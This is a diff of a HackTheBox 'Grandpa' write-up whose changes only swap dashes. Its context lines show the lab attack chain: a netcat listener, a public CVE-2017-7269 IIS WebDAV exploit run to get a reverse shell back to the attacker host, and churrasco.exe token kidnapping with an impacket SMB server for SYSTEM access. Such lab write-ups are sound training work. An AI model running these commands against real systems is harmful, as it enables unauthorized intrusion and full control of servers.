@@ -1,4 +1,4 @@
-# Grandpa — HackTheBox
+# Grandpa - HackTheBox
 
 | Field | Detail |
 |---|---|
@@ -29,15 +29,15 @@ nmap -sV -sC -p- 10.129.95.233
 
 Single open port: 80, Microsoft IIS 6.0. WebDAV active with dangerous methods exposed: PUT, MOVE, COPY, DELETE, PROPFIND.
 
-## Initial Access — CVE-2017-7269
+## Initial Access - CVE-2017-7269
 
 Buffer overflow in the WebDAV PROPFIND handler of IIS 6.0. A malformed `If:` header causes a stack overflow leading to arbitrary code execution.
 
 ```bash
-# Terminal 1 — listener
+# Terminal 1 - listener
 nc -lvnp 4444
 
-# Terminal 2 — exploit (https://github.com/geniuszly/CVE-2017-7269)
+# Terminal 2 - exploit (https://github.com/geniuszly/CVE-2017-7269)
 python3 GenWebDavIISExploit.py 10.129.95.233 80 10.10.15.48 4444
 ```
 
@@ -46,12 +46,12 @@ whoami
 nt authority\network service
 ```
 
-## Privilege Escalation — Token Kidnapping
+## Privilege Escalation - Token Kidnapping
 
 `network service` has `SeImpersonatePrivilege`. On Windows 2003, churrasco.exe exploits this to steal a SYSTEM token.
 
 ```bash
-# On Kali — serve files
+# On Kali - serve files
 impacket-smbserver share ~/Desktop/htb/grandpa
 
 # On Windows shell
@@ -79,7 +79,7 @@ type "C:\Documents and Settings\Harry\Desktop\user.txt"
 type "C:\Documents and Settings\Administrator\Desktop\root.txt"
 ```
 
-> Paths contain spaces — quotes required.
+> Paths contain spaces - quotes required.
 
 ## Lessons Learned
 
